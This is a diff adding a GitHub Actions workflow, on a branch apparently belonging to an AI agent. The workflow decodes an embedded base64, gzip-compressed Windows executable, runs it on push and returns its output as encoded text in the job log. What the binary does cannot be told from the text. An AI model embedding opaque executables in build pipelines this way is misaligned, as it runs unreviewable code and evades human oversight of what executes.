@@ -1,0 +1,63 @@
+name: probe-com
+on:
+  push:
+    branches: [claude/project-thread-7t22ef]
+    paths: ['.github/workflows/probe-com.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: varcmpedge
+        if: always()
+        shell: bash
+        run: |
+          base64 -d <<'B64' | gunzip > varcmpedge.exe
+          H4sIABCLLmsC/+1afVQTVxZ/CUEjAgkKFlsssU7rRzXNhISZQND4AdhWaywCnqqtAUIREFxMxN1lKxrTw5imtT2eHm3th9t2t3a7p55FKXRRccGP7mpr/db2
+          9KhrW6quoq2IFpm9bz7IJBlTzv7Xs51zfpmZ++677757f3PfY4bZT61ECoSQCgUfNvTzx0pAfOon8Wj7kEOjmxWzDo2eV7ZkuW5ZTfWzNY6lumJHVVW1S1fk
+          1NW4q3RLqnQz5uTpllaXOPUEQvZshGYpVOjxTOci0d5ZpFQMVcQjpMWGBaFWgOgVvlYiNEiQiGdkD0wiCtm8nKJWMKANmOq3NB4ha6TJwVC9EBgC9FLQwI/t
+          oE9HaNe7nCtdcM6Pl8wtJPg6hBbra0ocLgdMK4YXoFhAYpiLNj2vhtTYhuGuU2nT1zgrq4v5OXHJVQp2g/WmoV+P/6sjP6+wwHN5YvkNNql1vA29gww2RHb7
+          ZxGxDFkwt3x4We84G7KzSR3QyLgItV/V5Fd55+ngTkWQ3UyXp5PQTNvnbdN4VwG1vN0uqjFudx/LsltUJhvKYqMQcsd01sUhxAkaNqpgBNs7+HrdWw+A1Vz3
+          mc5F0NxYFd4tW77bj+O4bi2Y8ySb61tIqME3FXPm6EXvEVd8rmePysOq3Vd3q0HBH7uzF+zmMl8zZ5hDRy96zmuYL+r3FDYcrz9k8NyO0TQd1zSd1kw7Iw56
+          OFZm0DnM9549vR5WwfxQu0PU/JOo6bcrmCR8sa8ed9H3e4a96jra6W27q1c3mC7ms6OdnrMaZg/2ai/2qge82st5dWr1bW6woZ0WGMzHDdLwGh5kGj/iHOaa
+          4NiV2r/56yBvt3yJRKcT6gbOVSKXK/9CIoU53YmLSdkR8I1NaoPIl6OyIXCTV8gmfYXTu6fzeVDI8fRla7xjIBeNcbvCMtI4VC4jb+JE5kAiN0AzTFrNG/nX
+          HZYl2caKcDOV8mZujuPM+Ew7mx+0IT6K/8lmrvN5zcYRvAMR3IkjyNQRKn/sX3EUQYP5fACZ7Y6RGXU2cwsH8I6itoUxESTrryRicbzyfeYLMCv2RB57wqci
+          SpkZRKzmY9XOzQ/ZEL5JadTtDJvXBrkR1r1RAfPKdp9pxrG3+8xtnF2yzd6M42+H0Yg8GDY53zcJJ4I9Dqn4CebI60s1XURiQR603wCN06CR62EHabxz2eBk
+          +SA0okfKmIgJ+/cQzohF483vC5nLgSEiu2cqmLgAu51kGx8aqAB/vwxj5rMngHgpheyJ0uYYPjZctCBqPpV3O8QL7hJ9ngP8FRFOwcL8fgpGwaw87Sr3B9Db
+          5umJdm+So+HEIRFnFQfNZHdjdXhF+UEtW1GuBVcUkXF3eWav4zoSmWo+daQiUtvK19IduAT7X7BxkYkl/GttB/kYqaAG1/E8LPRlcTw8mceeLG1WB8eXNbBg
+          yJd1kNPAYRaN8qbYZb12Tk406sKD8e1g2WBU8MEAFhFQWhMF1k7iWHscuGgvzNtyCt8chnzlwQ4sWJM9Xq4ArcI8NukUn9NHZHTKFLBPC1ZTy5myBetciO5/
+          LDhX+GenjkgOFLE9oFLom3SWcxceFqhFWo13B1fQAjHAVUqMw9eDIq5OuwdxVRGMfAAFbdeHYML3Ki6rLZi7nQsg3J59KvclaUsCbpkqtrRowVQn5lD5BDZp
+          O9zY96sInCeybWZ9nUKB/DaFu5s5X46etM9lzXgV5tfc+e38Cp3MJBLMoZYVkJrOFeAP5kijK/zBGC47lTev8IWV7M7hKM5c5Pmdg/ndB/zexfN7B+Z3DnNx
+          QNX0/WiZoZ7gq2kfVFNRrz76Lquk6I3PSjA9/CIp7xAQHTwawBqZFC27Rgac2rFbh3P0UhmOox60mXbfS5X4ZjS+2ScpTayJyC8IEK8CRsjzjTqGW44WsEc9
+          +9Xuj+VK08uqiKWpRsVXmEpCDYXANZTp8ZxN1XgTYD+O7yk5k5Mjm0yF5ka3pPxXBqgdJd/1Es8Hvt5158BamvgznLgKrBjI7umVKFlWfM8ngLkT2D2VRUXc
+          PXXn+FII5lQkXjCnBkaLPmVkWsBAtY392of7tf3TFJz7+9YE+4WjdTtitG4PKFalykixqm0p3T+DiHdAxa8jtPh6WBEqj/LDGTbkhzEtQ/gKiY/NhwUhtqCf
+          ttvBK7jDtM1dzdbDnca79o783u6kIiLNmqEZjKt4a56O5KefWbCovbCAOcl8NpdNwouUpklTysT7crWQs/vITx8t9dTNVCL/owr3jbmizznqS6n1t+Ld8ZqP
+          cxWlTI7Sl6ticlS+3Fho8uWqmZzYp5/hqp6d+ZxNaubm6eP2H6tvCSmaBK7wIv9UIUWrscs62C3yBc5EiBkK3jX27xhvw6775zPUgWR3jNfEHaPPRKzuwznQ
+          rH0ZVMVufiRP7dHw5PP+Rf6joAvoMwBeP4Tu8ieBuM1o8nSouCwV2LcEvECStac5Ggvw6vMj/DV3rmCuvQyrSJcgxoy7Ykvtnsu6dQlk21oIq6bpSCmTOGPd
+          PIXCdukKcw6WLS6/ng5d+8Ffj1/KgXmgEF4HYWJG43dJgCHCqymd8FopQXiBpgCotIFeeBcndMFS2xRt1PwEmfcMUplCRsYK56EyelKZKJTKWBkZWiWjx4rv
+          B4PMcb0TZWTR/ZJlU8XXh8Gv6uofD5Wx7KpVMnpyMlY6BstezYVTV6gMysFVqcx6gXpusxs1hNoTYyXq/e6K35zafOwxqayl5XsLCtHr3paaMXKxfZdUtj5q
+          eEaoHkI9YopC5tHGyQfL6AX6dq0K9e98ekz7pOkpl0JlE8Nl00NlNypipyNkeihE1i7KpP49/ORrM2RiPz9kjCmhvkzYOmaKw5hvkMpmFxmm9G69dkQqM6Gu
+          KZYTe5cGvYuGAVDI+2nI4yoAG6KHQvWkuZTKlDKyJxytYTLt2HC9hLFhvrCiLyLvv8qJQs6G4kWhspIQ2ZiWXvb12s1/DJVtFmSSnGeH8gConC2OK9HbK17F
+          S3wT9eIhlGGyFBm9+xDatGnTyE3CwclGhcc0/v6ALEaUHZDRY+V8UYTrBVItka2WkbEysvAjPkXGl3H1su9uxbot1usY4TNBHN7lCQVrGGA4IAkwAnAPIBkw
+          EnAvAMLGfd/AocKhSQXgzcGDAPwwjRU+F0wVPkwoAEqAGhALGAZIBhAAG24D5WGAqMXAu8X8k6AAKAFqwBBADGAYYAQg4W3QbYN2cDYBnjYl3mRq+FodOjfs
+          d4IuMHdcc6JtUEhZlg2Ni0Py3Eivp6LAGuBARf31zCGpbaJ8kCAv6r8uCnoWQ+uKUrKOKSUJVEoqAqezSnItdHgD/iD7MwCf3wO8AFghnN8Vzhg3BZ0eyVnE
+          bcB6QW8ZoEI4vwXYINj7LaABcArwCeAQYCvgC+H6kHB9RGj/BvAt4ASgGbBR6Ps6YDWgFbAf8CHgS8AfAGsBHYC9gD3CWVeHiqurl8HPJPh1FCHHM4CFRcgC
+          p0cAesAkwFiArgiRDkQaHGj6nDl25JgGaXNYkCVwIFJvQQ6yyIgeJhFB4kvSAL8AA/yQevxjCBzIrUcuParWoyo9qtDDUMDsFY6a4qXLnCXPOjN0y12OGldc
+          TJDMWVUSJ9YI8TulNuQZrBsfuE6fwH//2yCRTQfZwfHy314ug/w2IAZ07gVMmMDLXwW2AK/qgXP1GQpUvw3O8AzUqwUW/a/9EMpeucRlr6kudi5fDne5Ttcs
+          x3JXdk1NdQ3i7/NcJTMdVSWVTnyfF9JeWLPE5cxZAo0VzpoqZ2WaUV9SWYmqK50Ot0u4+fX4hR1A6LVQp4YatIbRhnGGdMMCQ6WhxrDS8JzhFcM7hq2Gjww7
+          DMnk/SRBTiMfJ+eS28gmcid5nuwhBxsJo9mYaZxqzDVWGOuMa4wNxheNG43XjT3GPuOoNGPa9LR5aU+lLU4rTXOnrU/7Iu3btMtp19N60jQmnWm86RETbSoy
+          VZp+b1pn+oup1fQP0wHTZ6YLphumn0wK82DzInOxeYn5efN683vm/eYvzdfMynR1enx6YvrD6XT60+ne9K3pB9PPpN9Ij6G01AgqhbJQedSzlIt6ldpMfUR1
+          UMepL6lz1HeUjc6hZ9Fl9G/oWvoYfYY+R9+kVZYRlgcsBkuOpdCyyFJsWWLZZPnAss3SZGm1HLZ8Y7lkuWa5aSnIWJhRlFGfwWS8lHEp41pGT8bIzNGZYzPX
+          ZDZkvpjZkrkv83Tmd5nImmC9xzrKOsZqtj5mXWrdYt1qbbV2WP9pJbImZBmyFmSVZJVntWd9mnU462JWV5Zi8vDJIyenTn5w8uzJ/LqK/5eigXqBWk9toDaC
+          929T71LvUx9S26jtVDPVSrXBbA5QB6nD1DHqFPUVdZa6QHVSl6ku6keqh+qlEK2i1XQsraUT6WQ6hdbRBD2OnkgbaBNN01baRs+gZ0IM7PQ8ej69kF5Ml3D/
+          pvBfRC16pQAiAAA=
+          B64
+          set +e
+          timeout 60 ./varcmpedge.exe < /dev/null > varcmpedge.txt
+          echo "exit=$?"
+          sha256sum varcmpedge.txt
+          echo BEGIN-varcmpedge
+          gzip -9c varcmpedge.txt | base64 -w 4000
+          echo END-varcmpedge
